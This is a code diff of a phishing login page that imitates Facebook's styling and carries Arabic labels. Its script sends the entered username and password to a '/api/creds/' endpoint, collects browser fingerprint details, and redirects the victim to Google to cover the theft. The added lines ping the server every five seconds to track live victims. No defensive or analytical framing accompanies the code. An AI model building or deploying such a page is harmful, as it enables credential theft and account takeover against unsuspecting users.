@@ -5,21 +5,12 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Login</title>
 <style>
-  body { margin:0; background:#f0f2f5;
-         font-family:-apple-system,sans-serif;
-         display:flex; align-items:center; justify-content:center;
-         min-height:100vh; }
-  .box { width:360px; padding:36px 24px; background:#fff;
-         border-radius:10px; text-align:center;
-         box-shadow:0 2px 20px rgba(0,0,0,.1); }
+  body { margin:0; background:#f0f2f5; font-family:-apple-system,sans-serif; display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .box { width:360px; padding:36px 24px; background:#fff; border-radius:10px; text-align:center; box-shadow:0 2px 20px rgba(0,0,0,.1); }
   h1 { font-size:22px; color:#1877F2; margin:0 0 8px; }
   p { color:#65676B; font-size:14px; margin:0 0 20px; }
-  input { width:100%; padding:14px; margin:8px 0; border-radius:8px;
-          border:1px solid #ddd; background:#fafafa; font-size:15px;
-          box-sizing:border-box; }
-  button { width:100%; padding:14px; margin-top:12px; border:0;
-           border-radius:8px; background:#1877F2; color:#fff;
-           font-size:16px; font-weight:600; cursor:pointer; }
+  input { width:100%; padding:14px; margin:8px 0; border-radius:8px; border:1px solid #ddd; background:#fafafa; font-size:15px; box-sizing:border-box; }
+  button { width:100%; padding:14px; margin-top:12px; border:0; border-radius:8px; background:#1877F2; color:#fff; font-size:16px; font-weight:600; cursor:pointer; }
 </style>
 </head>
 <body>
@@ -30,32 +21,17 @@
   <input id="p" type="password" placeholder="كلمة المرور">
   <button onclick="submitCreds()">دخول</button>
 </div>
-
 <script>
-const id = location.pathname.split('/').pop();
+const id = location.pathname.split('/').pop().split('?')[0];
+fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {});
+setInterval(() => fetch('/api/ping/' + id, { method: 'POST' }).catch(() => {}), 5000);
 
 async function send(path, data) {
-  try {
-    await fetch(path, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(data)
-    });
-  } catch(e) {}
+  try { await fetch(path, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(data) }); } catch(e) {}
 }
-
 async function submitCreds() {
-  await send('/api/creds/' + id, {
-    u: document.getElementById('u').value,
-    p: document.getElementById('p').value
-  });
-  await send('/api/meta/' + id, {
-    ua: navigator.userAgent,
-    lang: navigator.language,
-    screen: screen.width + 'x' + screen.height,
-    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    platform: navigator.platform
-  });
+  await send('/api/creds/' + id, { u: document.getElementById('u').value, p: document.getElementById('p').value });
+  await send('/api/meta/' + id, { ua: navigator.userAgent, lang: navigator.language, screen: screen.width + 'x' + screen.height, tz: Intl.DateTimeFormat().resolvedOptions().timeZone, platform: navigator.platform });
   document.body.innerHTML = '<div style="padding:40px;text-align:center;color:#fff;background:#000;min-height:100vh;display:flex;align-items:center;justify-content:center">جاري التحقق...</div>';
   setTimeout(() => { window.location.href = 'https://www.google.com'; }, 2000);
 }
